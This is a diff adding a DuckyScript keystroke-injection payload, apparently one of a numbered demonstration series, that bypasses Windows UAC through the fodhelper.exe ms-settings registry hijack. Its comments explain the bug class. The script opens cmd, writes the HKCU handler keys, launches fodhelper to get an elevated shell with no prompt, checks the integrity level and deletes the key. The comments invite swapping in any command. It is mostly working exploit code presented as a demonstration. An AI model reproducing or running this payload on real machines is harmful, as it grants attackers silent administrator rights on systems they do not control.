@@ -1,0 +1,48 @@
+REM ============================================================
+REM  08 UAC BYPASS  -  expert
+REM ============================================================
+REM   What it proves: UAC is a prompt, not a boundary.
+REM
+REM   ATTACKER VIEW: UAC asks "may this run elevated?". It does not
+REM   ask "is this the program the user thinks it is?". fodhelper.exe
+REM   is a Microsoft-signed binary that auto-elevates and reads its
+REM   own registry settings. Write a setting, launch the binary, and
+REM   the setting's command runs elevated - with no prompt at all.
+REM
+REM   This works because the elevated process is trusted, and the
+REM   thing it launches is decided by a per-user registry key that
+REM   needs no admin rights to write. That is the whole bug class.
+REM
+REM   The payload here opens an elevated cmd. Nothing is changed.
+REM   Swap the MsSettings line for anything you like - that is the
+REM   demonstration.
+REM ============================================================
+
+DELAY 1500
+GUI r
+DELAY 700
+STRING cmd
+DELAY 500
+ENTER
+DELAY 900
+
+REM --- stage 1: point the handler at cmd.exe ---------------
+STRINGLN reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /v DelegateExecute /t REG_SZ /d "" /f
+DELAY 600
+STRINGLN reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /ve /t REG_SZ /d "cmd.exe" /f
+DELAY 600
+
+REM --- stage 2: launch the signed auto-elevating binary ----
+REM At this point an elevated cmd appears. No UAC prompt.
+STRINGLN start fodhelper.exe
+DELAY 2500
+
+REM --- stage 3: prove the level --------------------------
+STRINGLN whoami /groups | findstr /C:"S-1-16-12288"
+DELAY 1200
+REM S-1-16-12288 = High Mandatory Level = elevated
+
+REM --- stage 4: CLEAN UP, always --------------------------
+STRINGLN reg delete HKCU\Software\Classes\ms-settings /f
+DELAY 800
+STRINGLN exit
